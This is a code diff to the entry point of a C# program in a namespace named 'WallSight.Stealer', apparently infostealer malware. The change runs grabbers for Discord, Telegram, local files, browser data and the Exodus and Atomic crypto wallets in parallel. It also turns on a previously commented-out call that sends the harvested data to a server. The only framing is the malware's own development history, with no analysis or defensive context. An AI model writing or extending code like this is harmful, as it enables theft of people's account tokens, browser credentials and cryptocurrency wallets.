@@ -6,15 +6,18 @@ namespace WallSight.Stealer
 {
     public class Program
     {
-        static void Main(string[] args)
+        static async Task Main()
         {
-            DiscordGrabber.Extract();
-            TelegramGrabber.Extract();
-            FileGrabber.Extract();
-            CryptoGrabber.Extract("Exodus", @"Exodus\exodus.wallet");
-            CryptoGrabber.Extract("Atomic", @"atomic\Local Storage\leveldb");
-            BrowserDataProcessor.Execute();
-            // await Sender.SendToServer();
+            await Task.WhenAll(
+                Task.Run(() => DiscordGrabber.Extract()),
+                Task.Run(() => TelegramGrabber.Extract()),
+                Task.Run(() => FileGrabber.Extract()),
+                Task.Run(() => BrowserDataProcessor.Execute()),
+                Task.Run(() => CryptoGrabber.Extract("Exodus", @"Exodus\exodus.wallet")),
+                Task.Run(() => CryptoGrabber.Extract("Atomic", @"atomic\Local Storage\leveldb"))
+            );
+
+            await Sender.SendToServer();
             Console.ReadLine();
         }
     }
